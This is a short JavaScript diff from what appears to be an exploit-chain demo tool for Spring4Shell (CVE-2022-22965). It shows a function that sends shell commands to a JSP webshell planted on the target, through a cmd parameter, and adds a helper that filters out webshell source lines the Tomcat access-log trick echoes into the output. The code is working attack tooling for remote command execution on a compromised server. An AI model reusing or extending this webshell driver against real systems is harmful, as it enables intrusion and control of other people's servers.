@@ -54,11 +54,31 @@ export async function runWebshell(cmd) {
   const url = `${WEBSHELL_URL}?pwd=j&cmd=${encodeURIComponent(cmd)}`;
   try {
     const res = await fetch(url, { method: "GET" });
-    const out = (await res.text()).trim();
+    const out = cleanWebshellOutput(await res.text());
     return { ok: res.status === 200, status: res.status, output: out };
   } catch (e) {
     return { ok: false, status: 0, output: "", error: String(e) };
   }
+}
+
+/**
+ * The AccessLogValve appends every request to shell.jsp, so the file accumulates
+ * inert copies of the JSP webshell source (rendered as "-" text) alongside the
+ * real command output. Strip those echoed source lines so the demo log shows
+ * only the command results.
+ */
+function cleanWebshellOutput(raw) {
+  return raw
+    .split("\n")
+    .filter((line) => {
+      const t = line.trim();
+      if (t === "" || t === "-" || t === "//" || t === "- //" || t === "-//") return false;
+      // Drop the echoed JSP webshell source (the whole scriptlet is one line).
+      if (/request\.getParameter\(|out\.println\(new String|java\.io\.InputStream/.test(line)) return false;
+      return true;
+    })
+    .join("\n")
+    .trim();
 }
 
 // ---- stage 2: Spring4Shell (CVE-2022-22965) ---------------------------------
